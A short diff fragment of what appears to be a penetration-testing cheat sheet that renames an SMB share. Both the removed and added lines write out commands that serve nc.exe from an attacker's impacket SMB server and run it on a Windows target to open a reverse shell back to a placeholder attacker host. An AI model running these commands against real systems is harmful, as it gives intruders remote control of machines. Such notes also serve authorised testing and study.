@@ -14,10 +14,10 @@ https://github.com/byt3bl33d3r/CrackMapExec/wiki/Using-Credentials,-NULL-Session
 
 ### Download payload and trigger the reverse shell
 ```
-python /some/path/impacket/examples/smbserver.py theDir .
+python /some/path/impacket/examples/smbserver.py share .
 
 // on windows target or RCE
-copy \\<attackIP>\theDir\nc.exe C:\nc.exe;C:\nc.exe <attackIP> <PORT> -e cmd.exe
+copy \\<attackIP>\share\nc.exe C:\nc.exe;C:\nc.exe <attackIP> <PORT> -e cmd.exe
 ```
 
 ### Alternative
